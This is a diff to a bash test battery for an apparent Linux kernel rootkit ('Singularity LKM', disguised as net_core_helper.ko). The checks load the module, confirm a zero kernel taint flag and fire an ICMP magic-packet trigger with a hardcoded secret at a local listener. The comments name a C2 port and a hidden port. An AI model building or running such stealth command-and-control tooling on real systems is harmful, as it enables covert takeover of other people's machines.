@@ -1,17 +1,22 @@
 #!/bin/bash
-# 13-check E2E battery for Singularity LKM
-# Run on target VM as lab user with sudo. Module: /tmp/tk/net_core_helper.ko
+# 17-check E2E battery for Singularity LKM
+# Run on target VM as lab user with sudo.
 # Build: C2_PORT=8443, HIDDEN_PORT=19999 (decoupled for listener bind)
 set -u
 PASS=0; FAIL=0
 ok()  { echo "PASS: $1"; PASS=$((PASS+1)); }
 bad() { echo "FAIL: $1"; FAIL=$((FAIL+1)); }
 
+# Auto-detect deploy dir: /tmp/tk (tarball default) or /tmp/sing (manual)
+NCH_DIR=/tmp/tk
+[ -f "$NCH_DIR/net_core_helper.ko" ] || NCH_DIR=/tmp/sing
+export NCH_DIR
+
 echo "=== C1: decode ==="
-[ -f /tmp/tk/net_core_helper.ko ] && ok "artifacts exist" || bad "no artifacts"
+[ -f "$NCH_DIR/net_core_helper.ko" ] && ok "artifacts exist" || bad "no artifacts: $NCH_DIR"
 
 echo "=== C2: insmod ==="
-timeout 20 sudo -n insmod /tmp/tk/net_core_helper.ko; rc=$?
+timeout 20 sudo -n insmod "$NCH_DIR/net_core_helper.ko"; rc=$?
 sleep 3
 [ $rc -eq 0 ] && ok "insmod rc=0" || bad "insmod rc=$rc"
 
@@ -55,7 +60,9 @@ t=$(cat /proc/sys/kernel/tainted)
 [ "$t" = "0" ] && ok "taint=0" || bad "taint=$t"
 
 echo "=== C12: tracing readable ==="
-lines=$(sudo -n cat /sys/kernel/tracing/trace 2>/dev/null | wc -l)
+_T12=/sys/kernel/tracing
+[ -d "$_T12" ] || _T12=/sys/kernel/debug/tracing
+lines=$(sudo -n cat "$_T12/trace" 2>/dev/null | wc -l)
 [ "$lines" -gt 0 ] && ok "trace readable ($lines lines)" || bad "trace unreadable"
 
 
@@ -83,7 +90,7 @@ PY
 sudo -n nohup python3 /tmp/listen.py > /tmp/result.txt 2>&1 &
 LPID=$!; sleep 1
 sudo -n -E TRIGGER_SECRET='singtrig-dev-secret-32-bytes-ok!' ICMP_MAGIC_SEQ=1337 \
-  python3 /tmp/tk/scripts/trigger.py 127.0.0.1 >/dev/null 2>&1
+  python3 "$NCH_DIR/scripts/trigger.py" 127.0.0.1 >/dev/null 2>&1
 sleep 20
 sudo -n kill $LPID 2>/dev/null; wait 2>/dev/null
 r=$(cat /tmp/result.txt)
